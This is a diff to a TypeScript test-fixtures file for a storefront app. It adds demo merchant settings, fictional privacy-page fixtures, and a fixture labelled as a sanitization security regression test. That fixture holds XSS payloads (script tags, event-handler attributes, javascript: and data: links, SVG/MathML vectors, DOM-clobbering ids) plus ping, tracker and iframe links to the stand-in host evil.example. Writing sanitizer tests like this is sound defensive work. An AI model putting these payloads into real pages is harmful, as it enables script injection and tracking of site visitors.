@@ -327,3 +327,96 @@ export const EMPTY_COLLECTION_DETAIL_FIXTURE: PublicCollectionDetail = {
   products: [],
   hasMore: false,
 };
+
+export const KITROOM_POLICY_CONFIG_FIXTURE: StorefrontConfigResponse = {
+  ...KITROOM_CONFIG_FIXTURE,
+  merchant: {
+    ...KITROOM_CONFIG_FIXTURE.merchant,
+    legalName: "Kitroom Apparel Pvt. Ltd. (Demo)",
+    supportEmail: "hello@kitroom.example",
+    supportPhone: "+91-80-4000-1100",
+    grievanceOfficerName: "Rohan Deshmukh (Demo Grievance Officer)",
+    grievanceOfficerContact: "grievance@kitroom.example",
+  },
+  publishedPageSlugs: [
+    "about",
+    "shipping-and-delivery",
+    "returns-and-refunds",
+    "privacy-policy",
+    "terms-and-conditions",
+    "seller-information",
+  ],
+};
+
+export const KITROOM_PRIVACY_PAGE_FIXTURE: StorefrontPageResponse = {
+  id: "10000000-0000-4000-8000-000000000201",
+  slug: "privacy-policy",
+  title: "Privacy Policy",
+  seo: {
+    title: "Privacy Policy | Kitroom Apparel",
+    description: "Fictional demonstration privacy notice for Kitroom Apparel.",
+  },
+  publishedAt: "2026-12-18T10:00:00Z",
+  bodyText: [
+    "## Data Collection Notice",
+    "",
+    "This fictional demonstration privacy notice explains how **Kitroom Apparel Pvt. Ltd. (Demo)** collects account, delivery, and support information solely for order fulfilment demonstration.",
+    "",
+    "- Account details are scoped strictly to this merchant storefront.",
+    "- Shopper contact requests can be directed to [hello@kitroom.example](mailto:hello@kitroom.example).",
+    "- Review [Shipping & Delivery](/pages/shipping-and-delivery) or [Returns & Refunds](/pages/returns-and-refunds).",
+  ].join("\n"),
+  sections: [],
+};
+
+export const LOOMCRAFT_PRIVACY_PAGE_FIXTURE: StorefrontPageResponse = {
+  id: "20000000-0000-4000-8000-000000000201",
+  slug: "privacy-policy",
+  title: "Privacy Policy",
+  seo: {
+    title: "Privacy Policy | Loomcraft Goods",
+    description: "Fictional demonstration privacy terms for Loomcraft Goods.",
+  },
+  publishedAt: "2026-12-18T11:30:00Z",
+  bodyText:
+    "Fictional demonstration privacy notice for Loomcraft Home & Craft Pvt. Ltd. Inquiries are handled at care@loomcraft.example.",
+  sections: [],
+};
+
+export const MALICIOUS_HTML_PAGE_FIXTURE: StorefrontPageResponse = {
+  id: "10000000-0000-4000-8000-000000000999",
+  slug: "terms-and-conditions",
+  title: "Terms & Conditions",
+  seo: {
+    title: "Terms & Conditions",
+    description: "Sanitization security regression fixture.",
+  },
+  publishedAt: "2026-12-18T12:00:00Z",
+  bodyText: `
+    <h1>Injected Primary H1</h1>
+    <p id="body" name="cookie" style="color:red" onclick="window.__xss=true">
+      Read our <strong>policy terms</strong> or visit
+      <a href="/collections" id="clobber-link">verified collections</a>,
+      <a href="https://status.example.org/docs" ping="https://evil.example/log">external reference</a>,
+      <a href="javascript:alert(1)">malicious js link</a>,
+      <a href="data:text/html,<script>alert(1)</script>">data link</a>,
+      and <a href="//evil.example.com/phish">protocol relative link</a>.
+    </p>
+    <script>window.__xssExecuted = true;</script>
+    <style>body { display: none; }</style>
+    <svg onload="window.__xssExecuted = true"><script>alert(1)</script><circle /></svg>
+    <math><mtext><img src="x" onerror="window.__xssExecuted = true"></mtext></math>
+    <iframe src="https://evil.example.com/frame"></iframe>
+    <object data="https://evil.example.com/plugin.swf"></object>
+    <form id="clobberForm" action="https://evil.example.com"><input name="csrf" value="stolen" /></form>
+    <img src="https://evil.example.com/tracker.png" onerror="window.__xssExecuted = true" alt="Tracker" />
+    <img src="/api/v1/storefront/media/${KITROOM_MEDIA_ID_1}" onerror="alert(1)" alt="Approved studio image" />
+    <table>
+      <caption>Return Windows</caption>
+      <thead><tr><th>Category</th><th>Window</th></tr></thead>
+      <tbody><tr><td>Apparel</td><td>7 Days (Demo)</td></tr></tbody>
+    </table>
+    <p>Unclosed <em>emphasis <img src=x onerror=alert(2)>
+  `,
+  sections: [],
+};
